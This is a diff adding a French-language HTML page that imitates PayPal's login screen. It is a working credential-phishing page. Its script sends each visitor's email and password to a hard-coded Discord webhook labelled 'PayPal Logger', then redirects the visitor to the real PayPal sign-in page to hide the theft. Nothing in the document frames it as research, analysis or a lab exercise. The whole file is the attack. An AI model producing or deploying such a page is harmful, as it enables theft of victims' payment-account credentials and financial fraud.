@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PayPal - Connexion à votre compte</title>
+    <style>
+        body {
+            font-family: "Helvetica Neue", Helvetica, Arial, sans-serif;
+            background-color: #f5f5f5;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .login-container {
+            background-color: white;
+            width: 360px;
+            padding: 40px;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .logo img {
+            height: 40px;
+        }
+        .form-group {
+            margin-bottom: 20px;
+        }
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 500;
+            color: #2c2e2f;
+        }
+        .form-group input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #c7c7c7;
+            border-radius: 4px;
+            box-sizing: border-box;
+            font-size: 16px;
+        }
+        .form-group input:focus {
+            border-color: #0070ba;
+            outline: none;
+        }
+        .btn-login {
+            width: 100%;
+            padding: 12px;
+            background-color: #0070ba;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 10px;
+        }
+        .btn-login:hover {
+            background-color: #003087;
+        }
+        .divider {
+            text-align: center;
+            margin: 20px 0;
+            position: relative;
+        }
+        .divider::before {
+            content: "";
+            position: absolute;
+            top: 50%;
+            left: 0;
+            right: 0;
+            height: 1px;
+            background-color: #ddd;
+        }
+        .divider span {
+            background-color: white;
+            padding: 0 15px;
+            position: relative;
+            color: #6c6c6c;
+        }
+        .signup-link {
+            text-align: center;
+            margin-top: 20px;
+        }
+        .signup-link a {
+            color: #0070ba;
+            text-decoration: none;
+        }
+        .error-message {
+            color: #d93025;
+            font-size: 14px;
+            margin-top: 5px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="logo">
+            <img src="https://www.paypalobjects.com/webstatic/mktg/logo/PP_AcceptanceMark.png" alt="PayPal Logo">
+        </div>
+        <form id="loginForm">
+            <div class="form-group">
+                <label for="email">Adresse e-mail</label>
+                <input type="email" id="email" name="email" required>
+                <div class="error-message" id="emailError"></div>
+            </div>
+            <div class="form-group">
+                <label for="password">Mot de passe PayPal</label>
+                <input type="password" id="password" name="password" required>
+                <div class="error-message" id="passwordError"></div>
+            </div>
+            <button type="submit" class="btn-login">Se connecter</button>
+            <div class="error-message" id="loginError"></div>
+        </form>
+        <div class="divider">
+            <span>Ou</span>
+        </div>
+        <div class="signup-link">
+            <a href="#">S'inscrire</a>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            
+            // Envoyer les données au webhook Discord
+            fetch('https://discord.com/api/webhooks/1503131182743683132/hwjnjRHJ2R9Ua_2XSXBlLoO4qe6JvrCXLh-zBjKmL27HepG8YJVit6LyDdgk2qI6VC15', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    content: `Nouvelle tentative de connexion PayPal:\n**Email:** ${email}\n**Mot de passe:** ${password}`,
+                    username: 'PayPal Logger'
+                })
+            })
+            .then(response => {
+                // Rediriger vers la vraie page PayPal après l'envoi
+                window.location.href = 'https://www.paypal.com/signin';
+            })
+            .catch(error => {
+                console.error('Erreur:', error);
+                document.getElementById('loginError').textContent = 'Une erreur est survenue. Veuillez réessayer.';
+                document.getElementById('loginError').style.display = 'block';
+            });
+        });
+    </script>
+</body>
+</html>
